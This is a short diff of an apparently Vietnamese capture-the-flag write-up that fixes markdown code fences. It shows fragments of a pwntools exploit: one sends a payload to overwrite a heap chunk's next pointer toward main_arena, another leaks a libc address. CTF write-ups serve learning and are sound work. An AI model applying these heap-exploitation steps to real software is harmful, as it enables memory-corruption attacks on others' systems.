@@ -158,9 +158,12 @@ Truy cập chunk thứ 9 để ghi đè con trỏ `*next` thành nơi chứa `ma
         p.sendlineafter(b'(MB) to use:',b'0')
         p.sendlineafter(b'minutes to use:',b'0')
         p.sendafter(b'(1-5):',payload)
+```
+
 
 Truy cập chunk chứa `main_arena` và leak libc:
 
+```py
         p.sendlineafter(b'choice:',b'2')
         p.sendafter(b'username:',b'\x00')
         p.sendafter(b'password:',b'\x00')
